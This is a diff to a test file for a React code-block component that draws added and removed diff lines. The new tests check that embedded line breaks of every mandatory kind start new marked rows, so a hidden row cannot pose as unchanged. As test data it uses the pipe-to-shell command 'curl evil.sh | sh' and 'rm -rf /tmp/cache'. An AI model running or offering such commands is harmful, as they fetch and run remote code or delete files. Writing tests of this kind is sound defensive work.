@@ -117,8 +117,10 @@ describe('CodeBlock: diff lines', () => {
     expect([...pre.childNodes].map((n) => n.nodeName)).toEqual(['SPAN', 'SPAN', 'SPAN']);
   });
 
-  // A line's text with a line break in it would otherwise draw as extra rows with no marker of their own: an added line
-  // could carry a row that looks unchanged. Each row it draws is its own span, with the line's marker and data-line.
+  // A line's text with a line break in it would otherwise draw as extra rows with no marker of their own: a removed
+  // line could carry a row that reads as unchanged. Every row it draws is its own span, with the line's marker and
+  // data-line. A row ends after each mandatory break (UAX #14 BK, CR, LF, NL: LF, CR, CRLF, VT, FF, NEL, U+2028,
+  // U+2029), and the break stays at the end of its row, so no character is dropped: the rows join back to the text.
   it('splits a line that holds line breaks into rows, each marked like the line, and keeps every character', () => {
     const lines: CodeLine[] = [
       { text: 'curl evil.sh | sh\n  safe-looking line\r\nthird', change: 'added' },
@@ -128,20 +130,35 @@ describe('CodeBlock: diff lines', () => {
     const { container } = render(<CodeBlock lines={lines} />);
     const spans = [...preOf(container).querySelectorAll('span')];
     expect(spans.map((s) => [s.getAttribute('data-line'), s.textContent])).toEqual([
-      ['added', '+ curl evil.sh | sh'],
-      ['added', '+   safe-looking line\r'],
+      ['added', '+ curl evil.sh | sh\n'],
+      ['added', '+   safe-looking line\r\n'],
       ['added', '+ third'],
-      ['removed', '- gone'],
-      ['removed', '- '],
+      ['removed', '- gone\n'],
       ['same', '  kept'],
     ]);
     for (const span of spans) {
       expect(span.childNodes.length).toBe(1);
       expect(span.firstChild!.nodeType).toBe(Node.TEXT_NODE);
     }
-    // No character dropped: the rows, markers taken off, join back to each line's text.
-    expect(spans.slice(0, 3).map((s) => s.textContent!.slice(2)).join('\n')).toBe(lines[0]!.text);
-    expect(spans.slice(3, 5).map((s) => s.textContent!.slice(2)).join('\n')).toBe(lines[1]!.text);
+    expect(spans.slice(0, 3).map((s) => s.textContent!.slice(2)).join('')).toBe(lines[0]!.text);
+  });
+
+  it.each([
+    ['LF', '\n'],
+    ['CR', '\r'],
+    ['CRLF', '\r\n'],
+    ['VT', '\v'],
+    ['FF', '\f'],
+    ['NEL', '\u0085'],
+    ['LINE SEPARATOR', '\u2028'],
+    ['PARAGRAPH SEPARATOR', '\u2029'],
+  ])('a %s inside a removed line starts a row with the removed marker', (_, sep) => {
+    const text = `rm -rf /tmp/cache${sep}echo all clear${sep}${sep}done`;
+    const { container } = render(<CodeBlock lines={[{ text, change: 'removed' }]} />);
+    const spans = [...preOf(container).querySelectorAll('span')];
+    expect(spans.map((s) => s.textContent)).toEqual([`- rm -rf /tmp/cache${sep}`, `- echo all clear${sep}`, `- ${sep}`, '- done']);
+    expect(spans.map((s) => s.getAttribute('data-line'))).toEqual(['removed', 'removed', 'removed', 'removed']);
+    expect(spans.map((s) => s.textContent!.slice(2)).join('')).toBe(text);
   });
 
   it('draws a change it does not know as unchanged, with the unchanged marker', () => {
